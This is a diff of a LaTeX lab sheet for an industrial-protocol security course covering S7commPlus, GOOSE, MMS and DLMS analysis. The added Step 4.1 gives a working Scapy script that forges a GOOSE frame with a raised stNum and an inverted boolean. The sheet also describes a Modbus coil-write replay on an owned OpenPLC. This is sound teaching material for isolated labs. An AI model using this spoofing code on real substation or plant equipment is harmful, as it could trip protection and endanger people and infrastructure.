@@ -4,9 +4,10 @@
 \def\labNumber{03}
 \def\labTitle{Advanced Industrial Protocols on the Wire}
 \def\labSection{03}
-\def\labTime{3--4 hours}
+\def\labTime{3\textendash{}4 hours}
 
 \input{../../../template/lab-preamble.tex}
+\usepackage{needspace}
 
 \begin{document}
 \labheader
@@ -53,14 +54,19 @@ Work on a Linux VM (Debian / Ubuntu / Kali) you own. Install the dissector
 and crafting toolchain:
 \begin{lstlisting}[language=bash]
 sudo apt update
-sudo apt install -y wireshark tshark python3 python3-pip tcpdump
-# ICS dissectors ship with modern Wireshark: s7comm, s7comm-plus,
-# goose, mms, dlms. Confirm they are present:
+sudo apt install -y wireshark tshark python3 python3-pip tcpdump \
+  tcpreplay
+# Which ICS dissectors does this build carry?
 tshark -G protocols | grep -Ei 's7comm|goose|mms|dlms'
 \end{lstlisting}
-\emph{Expected:} at least \texttt{s7comm}, \texttt{s7comm-plus},
-\texttt{goose} and \texttt{mms} rows print. \texttt{dlms} appears on
-Wireshark $\ge$ 3.6; if absent, the DLMS step is read-only from the hex.
+\emph{Expected:} stock Wireshark prints \texttt{s7comm}, \texttt{goose},
+\texttt{r-goose} and \texttt{mms} (Debian~12's tshark~4.0 does; so does
+the \texttt{is-master-extras} container). \texttt{s7comm-plus} is
+\emph{not} upstream: it comes from the third-party S7comm-plus plugin
+(T.~Wiens, \emph{s7commwireshark}, SourceForge), which you build or
+install for your Wireshark version. Stock 4.0 also has no DLMS/COSEM
+dissector; if \texttt{dlms} does not print on your build, the DLMS
+stretch is read from the hex.
 \end{stepbox}
 
 \begin{stepbox}{1.2 -- Python crafting and parsing libraries}
@@ -70,12 +76,12 @@ pip3 install --user --break-system-packages scapy pyshark python-snap7
 # install here too if you run captures outside the container:
 pip3 install --user --break-system-packages asyncua "pymodbus[serial]"
 \end{lstlisting}
-\emph{Expected:} Scapy imports the contrib GOOSE layer:
-\begin{lstlisting}[language=bash]
-python3 -c 'from scapy.contrib.scada.goose import GOOSE, IEC_GOOSE; print("ok")'
-\end{lstlisting}
-prints \texttt{ok}. If the import path differs by Scapy version, use
-\texttt{from scapy.all import load\_contrib; load\_contrib("scada.goose")}.
+\emph{Expected:} \texttt{python3 -c 'import scapy; print(scapy.\_\_version\_\_)'}
+prints a version (the \texttt{is-master-extras} container pins 2.5.0).
+Scapy has \emph{no} GOOSE layer: \texttt{scapy.contrib.scada} holds only
+\texttt{iec104} and \texttt{pcom}, so \texttt{load\_contrib("scada.goose")}
+fails. This lab therefore edits GOOSE frames as raw bytes (Step~4.1) and
+has you write the layer yourself (Step~6.1).
 \end{stepbox}
 
 \begin{stepbox}{1.3 -- Sample PCAPs}
@@ -111,16 +117,19 @@ sourced and keep the mapping in your notes.
 \section*{2 -- S7commPlus: find the integrity field}
 
 \begin{stepbox}{2.1 -- Confirm the stack and the dissector}
-S7commPlus rides TPKT/COTP over TCP/102, same as classic S7comm. Filter
-for the protocol and confirm Wireshark decoded it:
+S7commPlus rides TPKT/COTP over TCP/102, same as classic S7comm. With
+the plugin installed, list the field names \emph{your} plugin version
+defines (they differ between releases), then filter for the protocol and
+confirm Wireshark decoded it:
 \begin{lstlisting}[language=bash]
-tshark -r ~/lab03/pcaps/s7p.pcapng -Y s7comm-plus -T fields \
-  -e frame.number -e s7comm-plus.header.protocolid \
-  -e s7comm-plus.header.type -e s7comm-plus.data.opcode | head -20
+tshark -G fields | cut -f3 | grep '^s7comm-plus' | head -40
+tshark -r ~/lab03/pcaps/s7p.pcapng -Y s7comm-plus -O s7comm-plus \
+  | head -60
 \end{lstlisting}
-\emph{Expected:} a column of frames with \texttt{protocolid = 0x72} (114),
-header \texttt{type} values such as \texttt{0x01} (Request),
-\texttt{0x02} (Response), \texttt{0x07} (Notification). The \texttt{0x72}
+\emph{Expected:} frames whose header shows protocol id \texttt{0x72}
+(114) and opcodes such as Request, Response and Notification; once you
+know the field names, a \texttt{-T fields} table of frame number,
+protocol version and opcode is the cleanest record. The \texttt{0x72}
 magic is the S7commPlus discriminator at offset~0 of the S7P payload
 (i.e.\ first byte after the 4-byte TPKT + 3-byte COTP DT header).
 \end{stepbox}
@@ -192,6 +201,7 @@ these two counters guard against replay, and only \emph{within} a state.
 \end{stepbox}
 
 \begin{stepbox}{3.3 -- Demonstrate the spoof logic on the capture}
+\needspace{7\baselineskip}
 You will show, on the captured stream, the exact bytes a spoofer would
 change -- no live injection yet. Pull the goosePdu of the last frame and
 identify the \texttt{stNum} and the boolean data member:
@@ -216,26 +226,59 @@ below targets the Bachelor stack's OpenPLC and is the safe default.
 \end{warnbox}
 
 \begin{stepbox}{4.1 -- Build the GOOSE spoof frame in Scapy}
-Construct a higher-\texttt{stNum} frame from the template you decoded.
-Adjust \texttt{appid}, \texttt{gocbRef}, \texttt{datSet}, \texttt{goID} to
-match your capture; set \texttt{stNum} to \texttt{max+1}:
+Build the spoof from the last captured frame, so \texttt{appID},
+\texttt{gocbRef}, \texttt{datSet} and \texttt{goID} match the stream.
+Scapy has no GOOSE layer, so \texttt{spoof\_goose.py} walks the BER
+tag-length-values of the \texttt{goosePdu} itself (\texttt{0x85} =
+\texttt{stNum}, \texttt{0x86} = \texttt{sqNum}, \texttt{0xAB} =
+\texttt{allData}, \texttt{0x83} inside it = boolean) and re-encodes the
+lengths:
 \begin{lstlisting}[language=Python]
-from scapy.all import Ether, sendp, load_contrib
-load_contrib("scada.goose")
-from scapy.contrib.scada.goose import GOOSE, IEC_GOOSE, GOOSEPDU
+from scapy.all import rdpcap, Ether, Raw, sendp
 
-frame = ( Ether(dst="01:0c:cd:01:00:01", type=0x88b8)
-        / GOOSE(appid=0x0001, length=None)
-        / IEC_GOOSE(... ) )   # fill gocbRef/datSet/goID from your capture
-# set the counters that define the attack:
-#   stNum = captured_max_stNum + 1 ; sqNum = 0 ; flip the boolean member
-frame.show2()                 # confirm the bytes before sending
+def tlv(t, v):                        # BER tag-length-value
+    n = len(v)
+    L = bytes([n]) if n < 128 else b"\x82" + n.to_bytes(2, "big")
+    return bytes([t]) + L + v
+
+def parse(b):                         # flat list of [tag, value]
+    out, i = [], 0
+    while i < len(b):
+        t, n = b[i], b[i + 1]; i += 2
+        if n & 0x80:
+            k = n & 0x7F; n = int.from_bytes(b[i:i + k], "big"); i += k
+        out.append([t, b[i:i + n]]); i += n
+    return out
+
+gs = [p for p in rdpcap("goose.pcapng") if p[Ether].type == 0x88B8]
+last = gs[-1]; raw = bytes(last[Ether].payload)
+(_, pdu), = parse(raw[8:])            # 0x61 goosePdu after 8-byte header
+fields = parse(pdu)
+for f in fields:
+    if f[0] == 0x85:                  # stNum := max + 1
+        st = int.from_bytes(f[1], "big") + 1
+        f[1] = st.to_bytes(st.bit_length() // 8 + 1, "big")
+    if f[0] == 0x86:                  # sqNum := 0
+        f[1] = b"\x00"
+    if f[0] == 0xAB:                  # allData: flip the first boolean
+        data = parse(f[1])
+        for d in data:
+            if d[0] == 0x83:
+                d[1] = b"\x00" if d[1][0] else b"\x01"; break
+        f[1] = b"".join(tlv(t, v) for t, v in data)
+apdu = tlv(0x61, b"".join(tlv(t, v) for t, v in fields))
+hdr = raw[:2] + (8 + len(apdu)).to_bytes(2, "big") + bytes(4)
+frame = Ether(src=last.src, dst=last.dst, type=0x88B8) / Raw(hdr + apdu)
+frame.show2()                         # confirm the bytes before sending
+# sendp(frame, iface="lab0")          # isolated segment only (4.2)
 \end{lstlisting}
-\emph{Expected:} \texttt{show2()} prints a GOOSE layer whose \texttt{stNum}
-is one above what you saw in Step~3.2 and whose data boolean is inverted.
-If your Scapy build lacks the GOOSE contrib, fall back to a raw
-\texttt{Ether()/Raw(load=bytes.fromhex(...))} built from the captured
-frame with the two counter bytes and the boolean edited by hand.
+\emph{Expected:} \texttt{show2()} prints the Ethernet header and a
+\texttt{Raw} payload. Write the frame to a file
+(\texttt{wrpcap("spoof.pcapng", [frame])}) and decode it with the Step~3.1
+\texttt{tshark} command: same \texttt{appid} and \texttt{goID},
+\texttt{stNum} one above the captured maximum, \texttt{sqNum}~0, and the
+boolean inverted. The script assumes an untagged frame; strip an 802.1Q
+tag first (Step~7.1).
 \end{stepbox}
 
 \begin{stepbox}{4.2 -- Replay on the isolated segment}
@@ -255,8 +298,11 @@ That instant acceptance is the vulnerability.
 \begin{stepbox}{4.3 -- Safe Modbus alternative on the Bachelor stack}
 If you do not have a GOOSE subscriber to target, demonstrate the identical
 ``craft + replay'' workflow against the owned OpenPLC. Bring the stack up
-(\texttt{cd bachelor/labs/\_stack \&\& docker compose up -d}), capture a
-Write Single Coil, then rebuild and replay it with Scapy:
+with the Master profile (\texttt{cd bachelor/labs/\_stack \&\& docker
+compose --profile master up -d}), capture a Write Single Coil, then
+rebuild and replay it with Scapy from \texttt{is-master-extras}
+(\texttt{docker compose exec master-extras python3}; the student
+container has no Scapy):
 \begin{lstlisting}[language=Python]
 from scapy.all import IP, TCP, Raw, send
 # 7-byte MBAP + PDU for Write Single Coil 0 -> ON (function 0x05):
@@ -279,7 +325,7 @@ PDUs. Decode the association and the service PDUs:
 \begin{lstlisting}[language=bash]
 tshark -r ~/lab03/pcaps/mms.pcapng -Y mms -T fields \
   -e frame.number -e mms.confirmedServiceRequest \
-  -e mms.confirmedServiceResponse -e mms.unconfirmed | head -30
+  -e mms.confirmedServiceResponse -e mms.unconfirmedService | head -30
 \end{lstlisting}
 \emph{Expected:} an \texttt{Initiate} (association) early, then
 \texttt{getNameList} / \texttt{read} / \texttt{write} confirmed services,
@@ -318,7 +364,8 @@ class MiniGOOSE(Packet):
     name = "MiniGOOSE"
     fields_desc = [
         ShortField("appid", 0),
-        FieldLenField("length", None, length_of="pdu", fmt="H"),
+        FieldLenField("length", None, length_of="pdu", fmt="H",
+                      adjust=lambda pkt, x: x + 8),   # incl. header
         ShortField("reserved1", 0),
         ShortField("reserved2", 0),
         StrLenField("pdu", b"", length_from=lambda p: p.length - 8),
@@ -344,9 +391,13 @@ opaque blob).
         you must capture on the same broadcast domain and disable any
         capture-side filtering that drops non-IP. Use
         \texttt{tcpdump -i lab0 ether proto 0x88b8 -w goose.pcapng}.
-  \item \textbf{Scapy GOOSE contrib import error.} Version skew; use
-        \texttt{load\_contrib("scada.goose")} or build the frame as raw
-        bytes from the captured hex.
+  \item \textbf{\texttt{No module named scapy.contrib.scada.goose}.}
+        Expected -- Scapy has no GOOSE layer; use the raw-bytes helper
+        of Step~4.1 or your Step~6.1 stub.
+  \item \textbf{\texttt{spoof\_goose.py} fails with an
+        \texttt{IndexError} or finds no \texttt{0x85}.} The capture is
+        VLAN-tagged (EtherType \texttt{0x8100}); re-capture untagged or
+        strip the tag (\texttt{editcap} / Scapy) first.
   \item \textbf{\texttt{tcpreplay} sends but subscriber ignores it.} Wrong
         interface or the destination multicast MAC does not match the
         subscriber's filter. Confirm \texttt{goose.appid} and the
@@ -362,7 +413,8 @@ opaque blob).
 
 \begin{stepbox}{8.1 -- Go further}
 \begin{itemize}[leftmargin=*, nosep]
-  \item \textbf{DLMS/COSEM auth level.} Decode \texttt{dlms.pcapng}, find
+  \item \textbf{DLMS/COSEM auth level.} Decode \texttt{dlms.pcapng} (a
+        DLMS-capable dissector, or by hand from the hex), find
         the \texttt{AARQ}, and read which authentication level (0 none,
         1 low/password, 2 high MD5-SHA1, 3 high-GMAC) the meter demanded.
         State which one a BSI~TR-03109 gateway would mandate.
@@ -402,6 +454,7 @@ Hand in:
 \section*{9 -- Further reading}
 
 \begin{notebox}
+\raggedright
 \begin{itemize}[leftmargin=*, nosep]
   \item IEC~61850 (multipart) -- substation communication; GOOSE in
         part~8-1, MMS mapping in parts~8-1/7-2.
@@ -412,8 +465,9 @@ Hand in:
         for the German smart-meter gateway profile.
   \item Lei, He et al. -- S7commPlus reverse-engineering papers,
         2017--2020 (KDF reproduction, integrity field analysis).
-  \item Wireshark dissector docs for \texttt{s7comm-plus}, \texttt{goose},
-        \texttt{mms}, \texttt{dlms}; Scapy \texttt{contrib.scada.goose}.
+  \item Wireshark dissector docs for \texttt{s7comm}, \texttt{goose},
+        \texttt{mms}; the third-party S7comm-plus plugin
+        (T.~Wiens, \emph{s7commwireshark}, SourceForge).
   \item ICS PCAP collections: \texttt{automayt/ICS-pcap},
         \texttt{ITI/ICS-Security-Tools}, Wireshark sample-captures wiki.
 \end{itemize}
